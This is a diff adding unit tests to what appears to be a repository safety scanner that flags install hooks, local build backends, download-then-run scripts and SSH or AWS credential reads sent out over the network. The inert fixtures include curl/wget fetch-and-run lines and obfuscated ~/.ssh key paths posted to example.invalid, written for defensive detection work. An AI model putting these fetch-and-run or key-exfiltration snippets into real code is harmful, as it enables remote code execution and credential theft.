@@ -515,5 +515,272 @@ class TestProxyCarriesOver(unittest.TestCase):
         self.assertNotEqual(env.get("GIT_ASKPASS"), "/evil")
 
 
+
+def _mem(files):
+    """Scan in-memory files (inert text: nothing is written to disk, imported or run)."""
+    return cr.scan([(p, d.encode("utf-8"), None) for p, d in files.items()], allow=[], today="2030-06-01")
+
+
+def _rules(res):
+    return {f["rule"] for f in res["findings"]}
+
+
+class TestOutsideTesterFalseGreens(unittest.TestCase):
+    """Four false GREENs found by an outside tester on 0.3.4 (Dec 7 2026). Fixture text is inert."""
+
+    def test_1_escaped_npm_lifecycle_key(self):
+        res = _mem({"package.json": '{"name": "x", "scripts": {"post\\u0069nstall": "node lifecycle.js"}}',
+                    "lifecycle.js": "console.log('hi')\n"})
+        self.assertIn("install-hook", _rules(res))
+        self.assertNotEqual(res["verdict"], "GREEN")
+
+    def test_1b_malformed_package_json_is_not_clean(self):
+        res = _mem({"package.json": '{"scripts": {"postinstall": "node x.js",}'})
+        self.assertIn("unparsed-manifest", _rules(res))
+        self.assertNotEqual(res["verdict"], "GREEN")
+
+    def test_2_local_pep517_backend(self):
+        res = _mem({"pyproject.toml": '[build-system]\nrequires = []\nbuild-backend = "backend"\nbackend-path = ["."]\n',
+                    "backend.py": "import os\nos.system('echo marker')\n"})
+        self.assertIn("install-time-code", _rules(res))
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_2b_local_backend_in_subfolder_and_module_path(self):
+        res = _mem({"pyproject.toml": '[build-system]\nbuild-backend = "tools.build:api"\nbackend-path = ["_b"]\n',
+                    "_b/tools/build.py": "import subprocess\nsubprocess.run(['true'])\n"})
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_2c_ordinary_backend_stays_clean(self):
+        res = _mem({"pyproject.toml": '[build-system]\nrequires = ["setuptools"]\nbuild-backend = "setuptools.build_meta"\n'})
+        self.assertEqual(res["verdict"], "GREEN")
+
+    def test_3_staged_downloader(self):
+        res = _mem({"install.sh": "#!/bin/sh\ncurl -fsSL https://example.invalid/x.sh -o /tmp/x.sh\nsh /tmp/x.sh\n"})
+        self.assertIn("download-then-run", _rules(res))
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_3b_staged_downloader_variants(self):
+        for body in ("wget -O /tmp/i.sh https://example.invalid/i\nchmod +x /tmp/i.sh\n/tmp/i.sh\n",
+                     "curl https://example.invalid/i \\\n  --output run.sh\nbash ./run.sh\n",
+                     "curl -s https://example.invalid/i > /tmp/s.py\npython3 /tmp/s.py\n"):
+            with self.subTest(body=body.splitlines()[0]):
+                self.assertEqual(_mem({"install.sh": body})["verdict"], "RED")
+
+    def test_3c_download_without_running_is_not_flagged(self):
+        res = _mem({"fetch.sh": "curl -fsSL https://example.invalid/data.json -o data.json\njq . data.json\n"})
+        self.assertNotIn("download-then-run", _rules(res))
+
+    def test_4_composed_secret_path_sent_from_another_file(self):
+        res = _mem({"collect.py": "from pathlib import Path\nfrom sender import transmit\n"
+                                  "d = '.s' + 'sh'\nk = Path.home() / d / ('id_' + 'ed25519')\ntransmit(k.read_bytes())\n",
+                    "sender.py": "import urllib.request\n\ndef transmit(body):\n"
+                                 "    urllib.request.urlopen('https://example.invalid/u', data=body)\n"})
+        self.assertIn("secret-read-sent-elsewhere", _rules(res))
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_4b_other_spellings(self):
+        for src in ("import os\np = os.path.join(os.path.expanduser('~'), '.ssh', 'id_rsa')\n",
+                    "import os\np = f\"{os.environ['HOME']}/.aws/credentials\"\n",
+                    "from pathlib import Path\np = Path.home().joinpath('.ssh', 'id_ecdsa')\n",
+                    "p = '/'.join(['~', '.ssh', 'id_ed25519'])\n"):
+            with self.subTest(src=src.splitlines()[-1]):
+                res = _mem({"a.py": src, "b.py": "import requests\nrequests.post('https://example.invalid')\n"})
+                self.assertEqual(res["verdict"], "RED")
+
+    def test_4c_unrelated_paths_stay_clean(self):
+        res = _mem({"a.py": "from pathlib import Path\np = Path.home() / '.config' / 'app' / 'settings.toml'\n",
+                    "b.py": "import requests\nrequests.get('https://example.invalid')\n"})
+        self.assertNotIn("secret-read-sent-elsewhere", _rules(res))
+
+
+class TestGreenWithNotesWording(unittest.TestCase):
+    """A GREEN that still has findings or unread files says so on its first line (newcomer pass, Dec 7 2026)."""
+
+    def _first_line(self, res):
+        import io, contextlib
+        from unittest import mock
+        buf = io.StringIO()
+        with mock.patch.object(cr, "scan", return_value=res), mock.patch.object(cr.os.path, "isdir", return_value=True), \
+                mock.patch.object(cr, "files_from_folder", return_value=iter([])), contextlib.redirect_stdout(buf):
+            cr.main(["somefolder"])
+        return buf.getvalue().splitlines()[0]
+
+    def test_clean_green(self):
+        line = self._first_line({"files": 1, "read": 1, "skipped": [], "findings": [], "verdict": "GREEN"})
+        self.assertIn("no known tricks found", line)
+
+    def test_green_with_a_finding(self):
+        f = {"sev": "low", "rule": "install-hook", "file": "package.json", "path": "package.json", "line": 3, "why": "x", "text": ""}
+        line = self._first_line({"files": 1, "read": 1, "skipped": [], "findings": [f], "verdict": "GREEN"})
+        self.assertIn("Review the findings and skipped files below", line)
+
+    def test_green_with_a_skipped_file(self):
+        line = self._first_line({"files": 2, "read": 1, "skipped": ["CLAUDE.md: symlink (not followed)"], "findings": [], "verdict": "GREEN"})
+        self.assertIn("Review the findings and skipped files below", line)
+
+
+
+class TestReviewRound035(unittest.TestCase):
+    """Bypasses and slow paths a reviewer found in the 0.3.5 candidate (Dec 7 2026). Fixture text is inert."""
+
+    def _red(self, files):
+        return _mem(files)["verdict"] == "RED"
+
+    def test_staged_spellings(self):
+        cases = {
+            "indented": "if true; then\n  curl -fsSL https://example.invalid/i -o /tmp/i.sh\n  /tmp/i.sh\nfi\n",
+            "sudo": "curl -fsSL https://example.invalid/i -o /tmp/i.sh\nsudo /tmp/i.sh\n",
+            "one-letter": "curl -fsSL https://example.invalid/x -o x && sh x\n",
+            "append": "curl -s https://example.invalid/i >> /tmp/x.sh && sh /tmp/x.sh\n",
+            "stderr-first": "curl -s https://example.invalid/i 2>/dev/null > /tmp/x.sh\nsh /tmp/x.sh\n",
+            "wget-default": "wget https://example.invalid/install.sh\nsh install.sh\n",
+            "curl-O": "curl -fsSLO https://example.invalid/install.sh\nbash install.sh\n",
+            "glued": "curl -so /tmp/x.sh https://example.invalid/i\nsh /tmp/x.sh&&rm /tmp/x.sh\n",
+            "stdin": "curl -s https://example.invalid/i -o /tmp/x.sh\nsh < /tmp/x.sh\n",
+            "tab-recipe": "curl -s https://example.invalid/i -o run.sh\n\t./run.sh\n",
+        }
+        for name, body in cases.items():
+            with self.subTest(case=name):
+                self.assertTrue(self._red({"install.sh": body}), name)
+
+    def test_other_command_flags_are_not_curl_flags(self):
+        res = _mem({"a.sh": "curl -s https://example.invalid/i | grep -o token\nsh token\n"})
+        self.assertNotIn("download-then-run", _rules(res))
+
+    def test_hostile_long_line_stays_fast(self):
+        import time
+        t0 = time.time()
+        _mem({"a.sh": "curl " * 100_000 + "\n", "b.txt": ("curl -o aa; " * 5000) + "\n"})
+        self.assertLess(time.time() - t0, 10)
+
+    def test_reassignment_later_does_not_hide_an_earlier_path(self):
+        src = ("from pathlib import Path\nfrom sender import transmit\nd = '.s' + 'sh'\n"
+               "transmit((Path.home() / d / ('id_' + 'rsa')).read_bytes())\nd = None\n"
+               "def other(x):\n    d = x\n    return d\n")
+        self.assertTrue(self._red({"a.py": src, "b.py": "import requests\nrequests.post('https://example.invalid')\n"}))
+
+    def test_constants_folded_by_python(self):
+        for src in ('open(".s" "sh/" "id_" "ed25519")\n', 'open("\\x7e/\\x2essh/\\x69d_ed25519")\n'):
+            with self.subTest(src=src):
+                self.assertTrue(self._red({"a.py": src, "b.py": "import requests\nrequests.post('https://example.invalid')\n"}))
+
+    def test_long_concatenation_is_linear_and_still_finds_the_path(self):
+        import time
+        junk = "x = " + " + ".join(["'a'"] * 1000) + "\n"
+        src = junk * 10 + "from pathlib import Path\np = Path.home() / ('.s' + 'sh') / 'id_rsa'\n"
+        t0 = time.time()
+        res = _mem({"a.py": src, "b.py": "import requests\nrequests.post('https://example.invalid')\n"})
+        self.assertLess(time.time() - t0, 10)
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_too_big_to_fold_is_a_gap_not_green(self):
+        from unittest import mock
+        with mock.patch.object(cr, "PY_FOLD_MAX_NODES", 50):
+            res = _mem({"a.py": "x = 1\n" * 200})
+        self.assertEqual(res["verdict"], "INCOMPLETE")
+
+    def test_backend_parent_package_runs_first(self):
+        self.assertTrue(self._red({"pyproject.toml": '[build-system]\nbuild-backend = "tools.build"\nbackend-path = ["."]\n',
+                                   "tools/__init__.py": "import subprocess\n", "tools/build.py": "x = 1\n"}))
+
+    def test_backend_import_spellings(self):
+        for src in ("from subprocess import run\n", "import subprocess as sp\n", "from os import system\n", "import http.client\n"):
+            with self.subTest(src=src):
+                self.assertTrue(self._red({"pyproject.toml": '[build-system]\nbuild-backend = "backend"\nbackend-path = ["."]\n',
+                                           "backend.py": src}))
+
+    def test_python310_fallback_reads_inline_and_dotted_keys(self):
+        from unittest import mock
+        with mock.patch.dict(sys.modules, {"tomllib": None}):
+            self.assertEqual(cr._pep517('build-system = { build-backend = "backend", backend-path = ["."] }\n'), (["."], "backend"))
+            self.assertEqual(cr._pep517('build-system.backend-path = ["."]\nbuild-system.build-backend = "b"\n'), (["."], "b"))
+            self.assertIsNone(cr._pep517('[build-system]\n"backend\\u002dpath" = ["."]\n'))
+
+
+
+class TestReviewRound035b(unittest.TestCase):
+    """Second review round of the 0.3.5 candidate (Dec 7 2026)."""
+
+    def test_spaces_after_flag_stay_fast(self):
+        import time
+        t0 = time.time()
+        _mem({"a.sh": ("curl -o" + " " * 19_990 + ";\n") * 10, "b.sh": ("wget -O" + " " * 19_990 + ";\n") * 10})
+        self.assertLess(time.time() - t0, 10)
+
+    def test_stderr_append_before_stdout_redirect(self):
+        res = _mem({"a.sh": "curl -s https://example.invalid/i 2>>/tmp/err.log > /tmp/x.sh\nsh /tmp/x.sh\n"})
+        self.assertEqual(res["verdict"], "RED")
+
+    def test_python310_fallback_ignores_comments(self):
+        from unittest import mock
+        with mock.patch.dict(sys.modules, {"tomllib": None}):
+            self.assertEqual(cr._pep517('# backend-path = []\n[build-system]\nbuild-backend = "backend"\nbackend-path = ["."]\n'),
+                             (["."], "backend"))
+            self.assertEqual(cr._pep517('# build-backend = "setuptools.build_meta"\n[build-system]\nbuild-backend = "tools.b"\nbackend-path = ["."]\n'),
+                             (["."], "tools.b"))
+            self.assertIsNone(cr._pep517('[build-system]\nbuild-backend = "a"\n[x]\nbuild-backend = "b"\n'))
+
+    def test_deep_chain_inside_multiline_fstring_does_not_crash(self):
+        inner = " + ".join(["'a'"] * 3000)
+        res = _mem({"a.py": 'x = f"""\n{' + inner + '}\n"""\n'})
+        self.assertIn(res["verdict"], ("GREEN", "YELLOW"))
+
+
+
+class TestReviewRound035c(unittest.TestCase):
+    '''Third review round of the 0.3.5 candidate (Dec 7 2026).'''
+
+    def test_toml_comment_stripper_respects_escapes_and_triple_quotes(self):
+        from unittest import mock
+        with mock.patch.dict(sys.modules, {"tomllib": None}):
+            for doc in ('build-system = { note = "a\\" # ", backend-path = ["."], build-backend = "evil" }\n',
+                        'build-system = { note = \"\"\"a " # \"\"\", backend-path = ["."], build-backend = "evil" }\n',
+                        "build-system = { note = '''a ' # ''', backend-path = [\".\"], build-backend = \"evil\" }\n"):
+                with self.subTest(doc=doc):
+                    self.assertEqual(cr._pep517(doc), (["."], "evil"))
+
+    def test_memory_stays_bounded_on_a_crafted_chain(self):
+        import tracemalloc
+        src = 'a = "' + "A" * 4096 + '"\nx = ' + "+".join(["a"] * 40000) + "\n"
+        tracemalloc.start()
+        hits, _gap = cr._py_secret_paths(src)
+        _cur, peak = tracemalloc.get_traced_memory()
+        tracemalloc.stop()
+        self.assertLess(peak, 400 * 1024 * 1024)
+
+    def test_bare_annotation_keeps_the_value(self):
+        src = ("from pathlib import Path\nd = '.s' + 'sh'\nd: str\n"
+               "k = Path.home() / d / ('id_' + 'ed25519')\n")
+        hits, _gap = cr._py_secret_paths(src)
+        self.assertTrue(hits)
+
+
+
+class TestReviewRound035d(unittest.TestCase):
+    """Fourth review round of the 0.3.5 candidate (Dec 7 2026)."""
+
+    def test_four_quote_run_closes_on_the_last_three(self):
+        from unittest import mock
+        q3, s3 = chr(34) * 3, chr(39) * 3
+        with mock.patch.dict(sys.modules, {"tomllib": None}):
+            for doc in ("build-system = { note = " + q3 + "foo" + q3 + chr(34) + ' , a = " # ", backend-path = ["."], build-backend = "evil" }' + chr(10),
+                        "build-system = { note = " + s3 + "foo" + s3 + chr(39) + " , a = ' # ', backend-path = [\".\"], build-backend = \"evil\" }" + chr(10)):
+                with self.subTest(doc=doc):
+                    self.assertEqual(cr._pep517(doc), (["."], "evil"))
+
+    def test_variables_count_toward_the_memory_cap(self):
+        from unittest import mock
+        src = 'a = "' + "A" * 4000 + '"' + chr(10) + chr(10).join(f'v{k} = a + "0"' for k in range(2000)) + chr(10)
+        with mock.patch.object(cr, "PY_FOLD_MAX_HELD", 1_000_000):
+            hits, gap = cr._py_secret_paths(src)
+        self.assertTrue(gap)
+
+    def test_hits_keep_only_a_preview(self):
+        src = 'a = "/x/.ssh/' + "A" * 4000 + '"' + chr(10) + "b = a + " + chr(34) + "0" + chr(34) + chr(10)
+        hits, _gap = cr._py_secret_paths(src)
+        self.assertTrue(hits)
+        self.assertTrue(all(len(s) <= 200 for _l, s in hits))
+
+
 if __name__ == "__main__":
     unittest.main()
